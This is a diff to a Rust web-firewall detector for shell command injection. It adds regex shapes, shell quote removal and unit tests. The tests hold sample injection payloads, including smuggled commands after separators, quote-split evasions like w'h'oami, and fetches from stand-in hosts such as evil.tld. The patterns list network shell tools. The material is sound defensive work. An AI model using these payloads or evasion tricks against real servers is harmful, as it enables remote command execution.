@@ -1,6 +1,6 @@
 use std::sync::LazyLock;
 
-use regex::RegexSet;
+use regex::{Regex, RegexSet};
 use waf_common::{DetectionResult, Phase, RequestCtx};
 
 use super::{Check, Lane1BodyBudget, request_targets};
@@ -29,6 +29,124 @@ static RCE_DESCS: &[&str] = &[
     "interpreter exec flag (sh -c / python -c / perl -e)",
 ];
 
+// ── RCE-001 — separator followed by a shell command ──────────────────────────
+//
+// The original pattern was a bare `[|;`]\s*(cat|ls|…|id|…)` and blocked
+// any text that merely *contained* a pipe next to a common word:
+// `name | id | email` (an API field list), a markdown table row
+// `| id | name | php |`, a cookie string `sid=abc; id=42`, or the
+// inline code span `` `ls -la` `` in a doc. That is a 403 on ordinary
+// business traffic, so the pattern now demands the *structure* of an
+// injection instead of the presence of a word. Three discriminations,
+// all of them things a regex can still see:
+//
+//  1. **Value-boundary prefix** — the separator must directly follow ONE
+//     unbroken token that itself starts at a value boundary (start of
+//     input, `=`, `"`, `:`, `,`, `[`, `{`, `(`, `?`, `'`). An injected
+//     payload is appended to a parameter value (`?cmd=1;id`,
+//     `{"cmd":"x|whoami"}`), so the data always sits directly in front
+//     of the separator. Prose and tables put whitespace there
+//     (`name | id`, `cd /tmp && rm -rf build`, `` Use `ls -la` ``) and
+//     no longer match. This is the regex-level stand-in for the AST
+//     rule's "leading stage must be a bare injected value"
+//     (`rce_ast.cmd_chain_injection` in content_security/detectors.rs).
+//  2. **Lower-case only** — only a lower-case name actually executes on
+//     a POSIX backend, so dropping `(?i)` removes title-cased prose
+//     (`Alexa | Echo Dot`, `Status | ID`) for free.
+//  3. **Command class decides how much context is required**:
+//       * unambiguous names (`whoami`, `mkfifo`, `wget`, …) are never
+//         field names, so a bare occurrence is enough;
+//       * ambiguous names (`id`, `cat`, `ls`, `php`, `base64`, `rm`,
+//         `echo`, …) are ordinary words, so they need either a non-pipe
+//         separator (`;`, `&&`, backtick, `||` — `x;id`) or an argument
+//         (`x|base64 -d`, `1|echo pwned`). `?sort=name|id` and
+//         `{"encoding":"hex|base64"}` stay clean;
+//       * destructive/exfil names (`rm`, `chmod`, `dd`, `curl`, …) get
+//         the one relaxation that lets a single space sit before the
+//         separator, but only with a flag or path argument — this is
+//         what makes `x && rm -rf /` visible to Lane1 while a pasted
+//         transcript (`cd /tmp && rm -rf build`) still passes, because
+//         its separator follows a *second* token, not the value head.
+//
+// A trailing `[^\w=.|-]`/end guard keeps `;id=42` (a cookie pair) and
+// `|id|name|` (a field list) out while `;id` at the end of a value and
+// `;id ` in front of an argument still fire.
+//
+// Two further shapes are recognised, each scoped so the prose and field-list
+// cases above stay clean. They are separate patterns ([`RCE_001_PIPE`],
+// [`RCE_001_LINE`]) reported as RCE-001, not alternatives of this one: added
+// to [`RCE_SET`] they multiply the states its lazy DFA has to build, and on a
+// 64 KiB body the set falls off the DFA and runs some 90 times slower. On
+// their own each costs about as much as one more pass of the set, and each
+// runs only on a value that holds its separator.
+//
+//  4. **A lone `|` in front of an ambiguous name** (`127.0.0.1|id`). Branch (b)
+//     refuses a single pipe because `?sort=name|id` is a field list, and that
+//     stays true: the token in front of the pipe has to look like the value an
+//     injection is appended to (it ends in a digit, as an address, port or id
+//     does, or carries an inner `.` or `/`, as a host name or a path does), or
+//     the pipe has to open the value. A word such as `name` qualifies for
+//     neither, and a markdown row `| id |` is excluded by allowing no space
+//     between an opening pipe and the command.
+//  5. **A newline (CR or LF) as the separator**, for every command class. A
+//     shell reads a line break as `;`, but multi-line prose puts one after
+//     every line, so this branch takes the value-like head of (4), or a value
+//     that opens with the line break, and asks more of what follows: an
+//     unambiguous name must end the line or be followed by whitespace or a
+//     separator, and an ambiguous one must stand alone on its line or carry a
+//     flag, path or numeric argument. `Skills:\npython`, `Hello\ncat food`,
+//     a YAML `id: 5` line and a pretty-printed JSON `"id": 1` key all stay
+//     clean.
+//
+// [`RceCheck::check`] also runs all three over a copy of each value with the
+// shell's word-splitting quotes removed (see [`without_shell_quoting`]), so
+// `w'h'oami` and `c"u"rl` read as the commands a shell would run.
+const RCE_001: &str = concat!(
+    // (1) value-boundary prefix
+    r#"(?:^[^\s|;&`]{1,64}|[=?:,"'\[{(][^\s|;&`]{0,64})"#,
+    r"(?:",
+    // (a) any separator + unambiguous command, bare
+    r"[|;&`]{1,2}[ \t]{0,4}",
+    r"(?:whoami|uname|passthru|popen|mkfifo|chmod|nmap|ncat|wget|curl|bash|zsh)",
+    r"(?:$|[^\w=.|-])",
+    r"|",
+    // (b) non-pipe separator + ambiguous command, bare
+    r"(?:[;&`]{1,2}|\|\|)[ \t]{0,4}",
+    r"(?:cat|ls|dir|sh|fish|nc|python[23]?|perl|ruby|php|exec|system|id|rm|echo|base64)",
+    r"(?:$|[^\w=.|-])",
+    r"|",
+    // (c) any separator + ambiguous command carrying an argument
+    r"[|;&`]{1,2}[ \t]{0,4}",
+    r"(?:cat|ls|dir|sh|fish|nc|python[23]?|perl|ruby|php|exec|system|id|rm|echo|base64)",
+    r#"[ \t]{1,4}[^\s;|&"'\]}]"#,
+    r"|",
+    // (d) one space tolerated before the separator, but only for a
+    //     destructive/exfil command with a flag or path argument
+    r"[ \t]{0,3}[|;&`]{1,2}[ \t]{0,4}",
+    r"(?:rm|chmod|chown|mkfifo|dd|shred|nc|ncat|netcat|wget|curl|base64|bash|sh|zsh|python[23]?|perl|ruby|php|cat)",
+    r"[ \t]{1,4}(?:[^\s;|&]{1,40}[ \t]{1,4}){0,1}(?:[-+]{1,2}[a-z0-9]|[^\s;|&]{0,40}/)",
+    r")",
+);
+
+/// RCE-001 shape 4: a lone `|` before an ambiguous command, behind a
+/// value-like head or opening the value.
+const RCE_001_PIPE: &str = concat!(
+    r#"(?:^|[=?:,"'\[{(])"#,
+    r"(?:(?:[^\s|;&`]{0,63}[0-9]|[^\s|;&`]{0,64}[./][A-Za-z0-9_-][^\s|;&`]{0,64})\|[ \t]{0,4}|\|)",
+    r"(?:cat|ls|dir|sh|fish|nc|python[23]?|perl|ruby|php|exec|system|id|rm|echo|base64)",
+    r"(?:$|[^\w=.|-])",
+);
+
+/// RCE-001 shape 5: a line break as the separator, behind a value-like head or
+/// opening the value.
+const RCE_001_LINE: &str = concat!(
+    r#"(?:(?:^|[=?:,"'\[{(])(?:[^\s|;&`]{0,63}[0-9]|[^\s|;&`]{0,64}[./][A-Za-z0-9_-][^\s|;&`]{0,64})|^|=)"#,
+    r"[\r\n]{1,2}[ \t]{0,4}",
+    r"(?:(?:whoami|uname|passthru|popen|mkfifo|chmod|nmap|ncat|wget|curl|bash|zsh)(?:$|[\s;|&`])",
+    r"|(?:cat|ls|dir|sh|fish|nc|netcat|python[23]?|perl|ruby|php|exec|system|id|rm|echo|base64|chown|dd|shred)",
+    r"(?:[ \t]{0,4}(?:$|[\r\n;|&`])|[ \t]{1,4}(?:[-+]{1,2}[A-Za-z0-9]|[^\s;|&`]{0,40}/|[0-9])))",
+);
+
 /// Fail-closed compile result (Low-1): see the equivalent comment in
 /// `sql_injection.rs` for the full rationale. `None` means the pattern set
 /// failed to compile; `check()` then treats every request as a match
@@ -36,74 +154,7 @@ static RCE_DESCS: &[&str] = &[
 /// match nothing and fail open.
 static RCE_SET: LazyLock<Option<RegexSet>> = LazyLock::new(|| {
     match RegexSet::new([
-        // ── RCE-001 — separator followed by a shell command ──────────────────
-        //
-        // The original pattern was a bare `[|;`]\s*(cat|ls|…|id|…)` and blocked
-        // any text that merely *contained* a pipe next to a common word:
-        // `name | id | email` (an API field list), a markdown table row
-        // `| id | name | php |`, a cookie string `sid=abc; id=42`, or the
-        // inline code span `` `ls -la` `` in a doc. That is a 403 on ordinary
-        // business traffic, so the pattern now demands the *structure* of an
-        // injection instead of the presence of a word. Three discriminations,
-        // all of them things a regex can still see:
-        //
-        //  1. **Value-boundary prefix** — the separator must directly follow ONE
-        //     unbroken token that itself starts at a value boundary (start of
-        //     input, `=`, `"`, `:`, `,`, `[`, `{`, `(`, `?`, `'`). An injected
-        //     payload is appended to a parameter value (`?cmd=1;id`,
-        //     `{"cmd":"x|whoami"}`), so the data always sits directly in front
-        //     of the separator. Prose and tables put whitespace there
-        //     (`name | id`, `cd /tmp && rm -rf build`, `` Use `ls -la` ``) and
-        //     no longer match. This is the regex-level stand-in for the AST
-        //     rule's "leading stage must be a bare injected value"
-        //     (`rce_ast.cmd_chain_injection` in content_security/detectors.rs).
-        //  2. **Lower-case only** — only a lower-case name actually executes on
-        //     a POSIX backend, so dropping `(?i)` removes title-cased prose
-        //     (`Alexa | Echo Dot`, `Status | ID`) for free.
-        //  3. **Command class decides how much context is required**:
-        //       * unambiguous names (`whoami`, `mkfifo`, `wget`, …) are never
-        //         field names, so a bare occurrence is enough;
-        //       * ambiguous names (`id`, `cat`, `ls`, `php`, `base64`, `rm`,
-        //         `echo`, …) are ordinary words, so they need either a non-pipe
-        //         separator (`;`, `&&`, backtick, `||` — `x;id`) or an argument
-        //         (`x|base64 -d`, `1|echo pwned`). `?sort=name|id` and
-        //         `{"encoding":"hex|base64"}` stay clean;
-        //       * destructive/exfil names (`rm`, `chmod`, `dd`, `curl`, …) get
-        //         the one relaxation that lets a single space sit before the
-        //         separator, but only with a flag or path argument — this is
-        //         what makes `x && rm -rf /` visible to Lane1 while a pasted
-        //         transcript (`cd /tmp && rm -rf build`) still passes, because
-        //         its separator follows a *second* token, not the value head.
-        //
-        // A trailing `[^\w=.|-]`/end guard keeps `;id=42` (a cookie pair) and
-        // `|id|name|` (a field list) out while `;id` at the end of a value and
-        // `;id ` in front of an argument still fire.
-        concat!(
-            // (1) value-boundary prefix
-            r#"(?:^[^\s|;&`]{1,64}|[=?:,"'\[{(][^\s|;&`]{0,64})"#,
-            r"(?:",
-            // (a) any separator + unambiguous command, bare
-            r"[|;&`]{1,2}[ \t]{0,4}",
-            r"(?:whoami|uname|passthru|popen|mkfifo|chmod|nmap|ncat|wget|curl|bash|zsh)",
-            r"(?:$|[^\w=.|-])",
-            r"|",
-            // (b) non-pipe separator + ambiguous command, bare
-            r"(?:[;&`]{1,2}|\|\|)[ \t]{0,4}",
-            r"(?:cat|ls|dir|sh|fish|nc|python[23]?|perl|ruby|php|exec|system|id|rm|echo|base64)",
-            r"(?:$|[^\w=.|-])",
-            r"|",
-            // (c) any separator + ambiguous command carrying an argument
-            r"[|;&`]{1,2}[ \t]{0,4}",
-            r"(?:cat|ls|dir|sh|fish|nc|python[23]?|perl|ruby|php|exec|system|id|rm|echo|base64)",
-            r#"[ \t]{1,4}[^\s;|&"'\]}]"#,
-            r"|",
-            // (d) one space tolerated before the separator, but only for a
-            //     destructive/exfil command with a flag or path argument
-            r"[ \t]{0,3}[|;&`]{1,2}[ \t]{0,4}",
-            r"(?:rm|chmod|chown|mkfifo|dd|shred|nc|ncat|netcat|wget|curl|base64|bash|sh|zsh|python[23]?|perl|ruby|php|cat)",
-            r"[ \t]{1,4}(?:[^\s;|&]{1,40}[ \t]{1,4}){0,1}(?:[-+]{1,2}[a-z0-9]|[^\s;|&]{0,40}/)",
-            r")",
-        ),
+        RCE_001,
         // ── RCE-002 — $() command substitution ───────────────────────────────
         // `$ (…)` with a space is NOT command substitution in any shell, so the
         // original `\$\s*\(` only added false positives on prose
@@ -197,6 +248,148 @@ static RCE_SET: LazyLock<Option<RegexSet>> = LazyLock::new(|| {
     }
 });
 
+/// RCE-001's three patterns as standalone matchers: the two scoped shapes for
+/// every value, and all three for the copy of a value with its word-splitting
+/// quotes removed.
+struct Rce001 {
+    base: Regex,
+    pipe: Regex,
+    line: Regex,
+}
+
+impl Rce001 {
+    /// Shapes 4 and 5, each only on a value that holds its separator.
+    fn scoped_shapes_match(&self, value: &str) -> bool {
+        (value.contains('|') && self.pipe.is_match(value))
+            || (value.contains(['\r', '\n']) && self.line.is_match(value))
+    }
+
+    /// Every RCE-001 shape.
+    fn any_shape_matches(&self, value: &str) -> bool {
+        self.base.is_match(value) || self.scoped_shapes_match(value)
+    }
+}
+
+/// Compiled from the same constants as the set entry, so the two cannot drift;
+/// `None` fails closed exactly as a failed set does.
+static RCE_001_MATCHERS: LazyLock<Option<Rce001>> = LazyLock::new(|| {
+    let compiled = Regex::new(RCE_001).and_then(|base| {
+        Ok(Rce001 {
+            base,
+            pipe: Regex::new(RCE_001_PIPE)?,
+            line: Regex::new(RCE_001_LINE)?,
+        })
+    });
+    match compiled {
+        Ok(matchers) => Some(matchers),
+        Err(e) => {
+            tracing::error!(
+                "BUG: RCE-001 failed to compile: {e} — failing closed \
+                 (this checker will now flag every request until the code is fixed)"
+            );
+            None
+        }
+    }
+});
+
+/// `value` with the shell quoting that splits a word removed, or `None` when
+/// nothing was removed, so the common case allocates nothing.
+///
+/// A shell joins `w'h'oami`, `c"u"rl`, `n\c` and `who^ami` (the last under
+/// `cmd.exe`) back into `whoami`, `curl`, `nc` and `whoami`; this is the
+/// quote-removal half of the `ModSecurity` `t:cmdLine` transformation. It is
+/// applied the way a shell applies it, one word at a time (a run of letters,
+/// digits, `_` and quoting characters), and only where it changes a word:
+///
+/// * a `'` or `"` is removed only when the word holds an even number of that
+///   quote and at least one of them sits between two word characters. That is
+///   quote splitting. A quote that only wraps a whole word (`"id"`, a CSV field
+///   or a JSON string) and a lone apostrophe (`i'd`, `user's`) are left alone,
+///   so `"name";"id"` does not turn into `name;id`;
+/// * a `\` or `^` is removed only between two word characters.
+///
+/// The other half of `t:cmdLine`, mapping `;` and `,` to a space, is
+/// deliberately not applied: RCE-001 anchors on `;` as a command separator, so
+/// mapping it away would hide `;w'h'oami` from the very pattern this copy
+/// exists for.
+fn without_shell_quoting(value: &str) -> Option<String> {
+    let bytes = value.as_bytes();
+    if !bytes.iter().copied().any(is_shell_quoting) {
+        return None;
+    }
+
+    // Byte offsets to drop, ascending. Every one is an ASCII byte, so it is
+    // also the offset of a whole `char`.
+    let mut drop = Vec::new();
+    let mut offset = 0;
+    for word in bytes.split(|&b| !(is_shell_word(b) || is_shell_quoting(b))) {
+        if word.iter().copied().any(is_shell_quoting) {
+            split_quoting(word, offset, &mut drop);
+        }
+        // `split` consumes exactly one separator byte after each word.
+        offset += word.len() + 1;
+    }
+    if drop.is_empty() {
+        return None;
+    }
+    Some(
+        value
+            .char_indices()
+            .filter(|(at, _)| drop.binary_search(at).is_err())
+            .map(|(_, c)| c)
+            .collect(),
+    )
+}
+
+const fn is_shell_quoting(b: u8) -> bool {
+    matches!(b, b'\\' | b'"' | b'\'' | b'^')
+}
+
+const fn is_shell_word(b: u8) -> bool {
+    b.is_ascii_alphanumeric() || b == b'_'
+}
+
+/// Push the offsets (relative to `base`) of the quoting bytes in one shell
+/// `word` that split it; see [`without_shell_quoting`].
+fn split_quoting(word: &[u8], base: usize, drop: &mut Vec<usize>) {
+    // A quoting byte is enclosed when its run of quoting bytes has a word
+    // byte on both sides. `word` holds only word and quoting bytes, so a run
+    // that neither starts the word nor reaches its end is enclosed.
+    let mut enclosed = vec![false; word.len()];
+    let mut run_start = None;
+    for (k, &b) in word.iter().enumerate() {
+        if is_shell_quoting(b) {
+            run_start.get_or_insert(k);
+        } else if let Some(start) = run_start.take()
+            && start > 0
+            && let Some(run) = enclosed.get_mut(start..k)
+        {
+            run.fill(true);
+        }
+    }
+
+    // A quote character splits the word when one of them is enclosed and
+    // they pair up, as the shell requires of a quote.
+    let splits = |quote: u8| {
+        let mut quotes = word.iter().zip(&enclosed).filter(|(b, _)| **b == quote);
+        let count = quotes.clone().count();
+        count % 2 == 0 && quotes.any(|(_, inside)| *inside)
+    };
+    let (single, double) = (splits(b'\''), splits(b'"'));
+
+    for (k, (&b, &inside)) in word.iter().zip(&enclosed).enumerate() {
+        let removable = match b {
+            b'\'' => single,
+            b'"' => double,
+            b'\\' | b'^' => inside,
+            _ => false,
+        };
+        if removable {
+            drop.push(base + k);
+        }
+    }
+}
+
 /// Remote Code Execution / Command Injection detection checker.
 pub struct RceCheck {
     /// How much request body this detector will read. See [`Lane1BodyBudget`].
@@ -237,7 +430,7 @@ impl Check for RceCheck {
             return None;
         }
 
-        let Some(set) = RCE_SET.as_ref() else {
+        let (Some(set), Some(rce_001)) = (RCE_SET.as_ref(), RCE_001_MATCHERS.as_ref()) else {
             // Fail-closed: the pattern set failed to compile at startup.
             return Some(DetectionResult {
                 rule_id: Some("RCE-000".to_string()),
@@ -257,6 +450,27 @@ impl Check for RceCheck {
                     rule_name: "RCE".to_string(),
                     phase: Phase::Rce,
                     detail: format!("{desc} detected in {location}"),
+                });
+            }
+            let desc = RCE_DESCS.first().copied().unwrap_or("RCE pattern");
+            if rce_001.scoped_shapes_match(&value) {
+                return Some(DetectionResult {
+                    rule_id: Some("RCE-001".to_string()),
+                    rule_name: "RCE".to_string(),
+                    phase: Phase::Rce,
+                    detail: format!("{desc} detected in {location}"),
+                });
+            }
+            // Quote splitting (`;w'h'oami`): the shell joins the pieces back
+            // into one word, so RCE-001 looks at the value the way it will.
+            if let Some(unquoted) = without_shell_quoting(&value)
+                && rce_001.any_shape_matches(&unquoted)
+            {
+                return Some(DetectionResult {
+                    rule_id: Some("RCE-001".to_string()),
+                    rule_name: "RCE".to_string(),
+                    phase: Phase::Rce,
+                    detail: format!("{desc} detected in {location} after shell quote removal"),
                 });
             }
         }
@@ -515,5 +729,144 @@ mod tests {
         let checker = RceCheck::new();
         let ctx = make_ctx("lang=bash&level=beginner", "");
         assert!(checker.check(&ctx).is_none());
+    }
+
+    fn rule_of(query: &str, body: &str) -> Option<String> {
+        RceCheck::new().check(&make_ctx(query, body)).and_then(|r| r.rule_id)
+    }
+
+    /// A short command behind a lone `|` fires when the token in front of the
+    /// pipe looks like the value an injection is appended to, or when the pipe
+    /// opens the value.
+    #[test]
+    fn lone_pipe_before_short_command_behind_a_value_is_detected() {
+        for (query, body) in [
+            ("host=127.0.0.1|id", ""),
+            ("", "127.0.0.1|id"),
+            ("", r#"{"host":"10.0.0.1|ls"}"#),
+            ("file=report.txt|cat", ""),
+            ("host=example.com| id", ""),
+            ("path=/var/tmp|ls", ""),
+            ("host=|id", ""),
+            ("", r#"{"cmd":"|php"}"#),
+        ] {
+            assert_eq!(
+                rule_of(query, body).as_deref(),
+                Some("RCE-001"),
+                "lone pipe must fire: {query:?} {body:?}"
+            );
+        }
+    }
+
+    /// The same shape behind a plain word or a pipe-delimited list is a field
+    /// list, as before.
+    #[test]
+    fn lone_pipe_after_a_word_stays_clean() {
+        for query in ["sort=name|id", "cols=name|ls", "x=| id |", "fields=id|name|email"] {
+            assert!(rule_of(query, "").is_none(), "field list must not fire: {query}");
+        }
+    }
+
+    /// A line break is a command separator for every command class.
+    #[test]
+    fn newline_separator_is_detected() {
+        for body in [
+            "127.0.0.1\nid",
+            "127.0.0.1\r\nid",
+            "host=10.0.0.1\nwhoami",
+            "x=1\ncat /etc/hosts",
+            "1\nls -la",
+            "1\nnc 10.0.0.9 4444",
+            "example.com\ncurl http://evil.tld/x",
+            "\nid",
+            "host=\nuname -a",
+        ] {
+            assert_eq!(
+                rule_of("", body).as_deref(),
+                Some("RCE-001"),
+                "newline-separated command must fire: {body:?}"
+            );
+        }
+    }
+
+    /// Multi-line text puts a line break after every line; none of these is a
+    /// command line behind an injected value.
+    #[test]
+    fn multi_line_text_stays_clean() {
+        for body in [
+            "Skills:\npython\nruby\nperl",
+            "Animals:\ncat\ndog",
+            "Hello\ncat food is on sale",
+            "Hi team,\ncurl is failing on the build box",
+            "metadata:\n  id: 5\n  name: demo",
+            "{\n  \"host\": \"10.0.0.1\",\n  \"id\": 7,\n  \"ls\": [1, 2]\n}",
+            "version 2\ncurl: (7) Failed to connect",
+            "Steps to reproduce:\ncd /srv/app\nls -la",
+            "order=42\ncat litter, large bag",
+        ] {
+            assert!(rule_of("", body).is_none(), "multi-line text must not fire: {body:?}");
+        }
+    }
+
+    /// Quote splitting: the shell joins the pieces back into one word.
+    #[test]
+    fn quote_split_commands_are_detected() {
+        for (query, body) in [
+            ("host=127.0.0.1;w'h'oami", ""),
+            ("", "127.0.0.1;c'u'rl http://evil/x"),
+            ("", "127.0.0.1;w\"g\"et http://evil/x"),
+            ("", "127.0.0.1;n'c' evil 9001"),
+            ("", "127.0.0.1;u'n'ame -a"),
+            ("", "127.0.0.1;\"w\"hoami"),
+            ("", "127.0.0.1;n\\c 10.0.0.9 4444"),
+            ("", "127.0.0.1;who^ami"),
+            ("", r#"{"cmd":"x;w'h'oami"}"#),
+            ("", "127.0.0.1|i''d"),
+        ] {
+            let hit = RceCheck::new().check(&make_ctx(query, body));
+            assert_eq!(
+                hit.as_ref().and_then(|r| r.rule_id.as_deref()),
+                Some("RCE-001"),
+                "quote-split command must fire: {query:?} {body:?}"
+            );
+        }
+    }
+
+    /// Quotes that wrap a whole word (a quoted CSV field, a JSON string) and
+    /// lone apostrophes (contractions) are not quote splitting, and removing
+    /// them would invent separators and commands the text does not contain.
+    #[test]
+    fn quoting_that_does_not_split_a_word_stays_clean() {
+        for body in [
+            "\"name\";\"id\";\"email\"\n\"Ann\";\"7\";\"ann@example.org\"",
+            "\"Name\";\"id\";\"O'Brien\"",
+            r#"{"delimiter":";","id":42}"#,
+            "ok; i'd say yes",
+            "Sure; i'd love to, it's fine",
+            "rock'n'roll; it's fine",
+            "It's the user's choice; I'd say 'yes'.",
+        ] {
+            assert!(rule_of("", body).is_none(), "quoting must not fire: {body:?}");
+        }
+    }
+
+    #[test]
+    fn shell_quote_removal_is_word_scoped() {
+        assert_eq!(without_shell_quoting("plain text").as_deref(), None);
+        assert_eq!(without_shell_quoting(";w'h'oami").as_deref(), Some(";whoami"));
+        assert_eq!(without_shell_quoting(";n'c' x").as_deref(), Some(";nc x"));
+        assert_eq!(without_shell_quoting(";\"w\"hoami").as_deref(), Some(";whoami"));
+        assert_eq!(without_shell_quoting("n\\c who^ami").as_deref(), Some("nc whoami"));
+        assert_eq!(
+            without_shell_quoting(r#"{"q":"x;w'h'oami"}"#).as_deref(),
+            Some(r#"{"q":"x;whoami"}"#)
+        );
+        // Whole-word quotes, lone apostrophes and unpaired quotes stay.
+        assert_eq!(without_shell_quoting("\"a\";\"id\"").as_deref(), None);
+        assert_eq!(without_shell_quoting("i'd").as_deref(), None);
+        assert_eq!(without_shell_quoting("w'h'o'ami").as_deref(), None);
+        assert_eq!(without_shell_quoting(";'whoami'").as_deref(), None);
+        // Multi-byte text around the removed bytes survives intact.
+        assert_eq!(without_shell_quoting("é;c'u'rl ü").as_deref(), Some("é;curl ü"));
     }
 }
